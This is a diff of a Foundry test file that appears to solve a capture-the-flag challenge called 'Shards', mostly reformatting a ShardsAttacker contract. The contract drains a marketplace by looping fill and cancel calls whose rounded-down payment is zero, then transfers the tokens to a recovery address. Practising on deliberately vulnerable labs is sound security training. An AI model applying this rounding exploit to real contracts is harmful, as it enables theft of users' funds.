@@ -115,8 +115,7 @@ contract ShardsChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_shards() public checkSolvedByPlayer {
-        
-        ShardsAttacker attacker = new ShardsAttacker(token, nft,feeVault,marketplace, staking, recovery);
+        ShardsAttacker attacker = new ShardsAttacker(token, nft, feeVault, marketplace, staking, recovery);
         attacker.attack();
     }
 
@@ -140,10 +139,7 @@ contract ShardsChallenge is Test {
     }
 }
 
-
-
 contract ShardsAttacker {
-
     uint256 constant STAKING_REWARDS = 100_000e18;
     uint256 constant NFT_SUPPLY = 50;
     uint256 constant SELLER_NFT_BALANCE = 1;
@@ -177,46 +173,41 @@ contract ShardsAttacker {
     }
 
     function attack() external {
-        // fee = 75e19 = SELLER_DVT_BALANCE 
+        // fee = 75e19 = SELLER_DVT_BALANCE
         token.approve(address(marketplace), SELLER_DVT_BALANCE);
         // calculate the want for fill function which payment is zero
         //want * (price * rate / 1e6) / totalShards < 1
-        uint256 nftPriceDvt = FixedPointMathLib.mulDivDown(uint256(NFT_OFFER_PRICE),MARKETPLACE_INITIAL_RATE, 1e6);
-        uint256 wantmin= NFT_OFFER_SHARDS  / nftPriceDvt;
-     
-        uint64 offerId = 1;     
+        uint256 nftPriceDvt = FixedPointMathLib.mulDivDown(uint256(NFT_OFFER_PRICE), MARKETPLACE_INITIAL_RATE, 1e6);
+        uint256 wantmin = NFT_OFFER_SHARDS / nftPriceDvt;
 
+        uint64 offerId = 1;
 
         // attack: if the marktPlacebalance > 0, fill and cancel the offer
-        while(token.balanceOf(address(marketplace)) > SELLER_DVT_BALANCE * 1e16 / 100e18) {
-            // current balance of the attack contract 
+        while (token.balanceOf(address(marketplace)) > SELLER_DVT_BALANCE * 1e16 / 100e18) {
+            // current balance of the attack contract
             // at beginning it is 0
             uint256 want;
             uint256 currentBalance = token.balanceOf(address(this));
             // the amount which can get when call cancel maximal is balanceOf marktPlace
-            uint256 cancelMaxWant = token.balanceOf(address(marketplace)) * 1e6/ MARKETPLACE_INITIAL_RATE;
+            uint256 cancelMaxWant = token.balanceOf(address(marketplace)) * 1e6 / MARKETPLACE_INITIAL_RATE;
             uint256 balanceWant = currentBalance * NFT_OFFER_SHARDS / nftPriceDvt;
-            // if balance is 0, 
-            if (currentBalance ==0) {
+            // if balance is 0,
+            if (currentBalance == 0) {
                 want = wantmin;
-            }else {
-                
-               want = (balanceWant > cancelMaxWant) ? cancelMaxWant : balanceWant;
-               
+            } else {
+                want = (balanceWant > cancelMaxWant) ? cancelMaxWant : balanceWant;
             }
-       
-            uint256 purchaseIndex =marketplace.fill(offerId, want);
-            marketplace.cancel(offerId,purchaseIndex);
+
+            uint256 purchaseIndex = marketplace.fill(offerId, want);
+            marketplace.cancel(offerId, purchaseIndex);
 
             if (token.balanceOf(address(marketplace)) < 1e18) {
                 break;
+            }
+            console2.log("token balance in marketplace:", token.balanceOf(address(marketplace)));
+            console2.log("token balance in attack contract:", token.balanceOf(address(this)));
         }
-        console2.log("token balance in marketplace:", token.balanceOf(address(marketplace)));
-        console2.log("token balance in attack contract:", token.balanceOf(address(this)));
-                       
-        }
-    
+
         token.transfer(recovery, token.balanceOf(address(this)));
-       
     }
 }
